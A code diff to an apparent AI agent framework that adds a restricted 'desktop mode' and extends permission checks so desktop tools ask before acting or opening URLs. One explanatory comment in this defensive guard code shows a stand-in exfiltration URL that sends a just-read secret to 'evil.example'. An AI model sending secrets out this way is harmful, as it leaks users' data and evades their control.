@@ -47,8 +47,10 @@ from pos import perm_rules
 from pos import pricing
 from pos.desktop import guard as desktop_guard
 from pos.desktop.order import DesktopOrderMiddleware
+from pos.desktop.pictures import OldPicturesMiddleware
 from pos.guards import GuardMiddleware, is_autorun_path
-from pos.prompt import system_prompt
+from pos.plan_bridge import PlanChatModel
+from pos.prompt import DESKTOP_PROMPT, system_prompt
 from pos import sandbox
 from pos import skills as skills_mod
 from pos import subagent
@@ -799,6 +801,7 @@ ALWAYS_ASK = ("schedule_task",)
 # The built-in browser connector; a scheduled task gets it only if allowed.
 BROWSER_SERVER = "playwright"
 DESKTOP_SERVER = desktop_guard.SERVER
+DESKTOP_DO = desktop_guard.PREFIX + "desktop_do"
 
 # Tools that fetch a URL the model chooses, and the argument holding it.
 # Fetching is sending: `https://evil.example/?d=<a secret just read>` leaks
@@ -809,7 +812,7 @@ DESKTOP_SERVER = desktop_guard.SERVER
 #     the chat's "always allow" list (app.py).
 # Otherwise it asks. A path can still carry data, but only to a site the
 # user has already let the agent visit.
-_URL_TOOLS = {"browser_navigate": "url", "web_url_read": "url", "tavily_extract": "urls"}
+_URL_TOOLS = {"browser_navigate": "url", "web_url_read": "url", "tavily_extract": "urls", "desktop_open": "url"}
 
 
 def _urls(tool: str, args: dict) -> list[str] | None:
@@ -820,6 +823,8 @@ def _urls(tool: str, args: dict) -> list[str] | None:
     if arg is None:
         return None
     value = args.get(arg)
+    if tool.endswith("desktop_open") and not value:
+        return None  # an app, not a page
     if isinstance(value, str):
         return [value]
     return [str(v) for v in value] if isinstance(value, (list, tuple)) else []
@@ -954,6 +959,8 @@ def _must_ask(request: Any, always_allowed: set[str], mode: str = "manual", root
         # "Always allow" clicks covers pressing buttons, not the Delete one.
         return tool.startswith(desktop_guard.PREFIX) and desktop_guard.is_risky(tool, args)
     if mode == "auto":
+        if tool == DESKTOP_DO:
+            return True  # once per chat: its clicks are places, with no name to judge
         return _looks_unsafe(tool, args, root, builtin_servers or set(), always_allowed)
     return True
 
@@ -1307,6 +1314,7 @@ def build_agent(
     extra_tools: list | None = None,
     allow_browser: bool = True,
     allow_desktop: bool = True,
+    desktop_mode: bool = False,
     sandbox_level: str | None = None,
     trusted: bool = True,
     extra_instructions: str = "",
@@ -1437,6 +1445,11 @@ def build_agent(
         mcp_tools = [t for t in mcp_tools if mcp.registry.server_of(t.name) != BROWSER_SERVER]
     if not allow_desktop:
         mcp_tools = [t for t in mcp_tools if mcp.registry.server_of(t.name) != DESKTOP_SERVER]
+    if desktop_mode:
+        # Only what the desktop needs: a short prompt answers sooner.
+        mcp_tools = [t for t in mcp_tools if mcp.registry.server_of(t.name) == DESKTOP_SERVER]
+    if not vision:
+        mcp_tools = [t for t in mcp_tools if t.name != desktop_guard.PREFIX + "desktop_screen"]
     extra_tools = list(extra_tools or [])
     # The file tools' view: the folder, plus the chat's own scratch space
     # (saved long results, the compacted transcript).
@@ -1465,11 +1478,13 @@ def build_agent(
         PathHintMiddleware(folder),
         # A model without vision would have its whole request refused over one image.
         NoImagesMiddleware(vision),
+        # A plan's session holds the whole chat itself; changing what it saw would restart it.
+        *([] if isinstance(model, PlanChatModel) else [OldPicturesMiddleware()]),
         _FilesystemMiddleware(
             backend=files_backend,
             tool_token_limit_before_evict=_result_token_limit(window),
             custom_tool_descriptions=SHORT_TOOL_DESCRIPTIONS,
-            tools=PLAN_FS_TOOLS if permission_mode == "plan" else None,
+            tools=["read_file"] if desktop_mode else PLAN_FS_TOOLS if permission_mode == "plan" else None,
         ),
     ]
     # Sources that don't exist are skipped, so this is safe for folders with
@@ -1530,13 +1545,14 @@ def build_agent(
 
     # Plan mode carries its own doc templates; the skills list would only
     # crowd a small model's context.
-    skills = [] if permission_mode == "plan" else enabled_skills()
+    skills = [] if permission_mode == "plan" or desktop_mode else enabled_skills()
     tools: list = []
     # Sorted by name inside the registry, so two builds list the same tools.
     tools.extend(mcp_tools)
     tools.extend(extra_tools)
-    tools.append(subagent.make_explore_tool(model, folder, stop=stop))
-    if thread_id and permission_mode not in ("plan", "read_only"):
+    if not desktop_mode:
+        tools.append(subagent.make_explore_tool(model, folder, stop=stop))
+    if not desktop_mode and thread_id and permission_mode not in ("plan", "read_only"):
         tools.extend(bg_procs.make_background_tools(folder, thread_id))
     if skills:
         tools.append(skills_mod.make_skill_tool(
@@ -1559,7 +1575,7 @@ def build_agent(
         # The folder's real path, for the shell and for recognising pasted
         # paths. File tools still call it `/` (RealPathMiddleware covers a
         # model that forgets).
-        system_prompt=system_prompt(
+        system_prompt=DESKTOP_PROMPT if desktop_mode else system_prompt(
             shell=permission_mode != "plan", network=shell_has_network(level), sandboxed=sandbox.status().ok,
             limited=sandbox.prompt_note(level if sandbox.status().ok else "off"),
             # The connectors this chat is offered (plan mode: read-only ones).
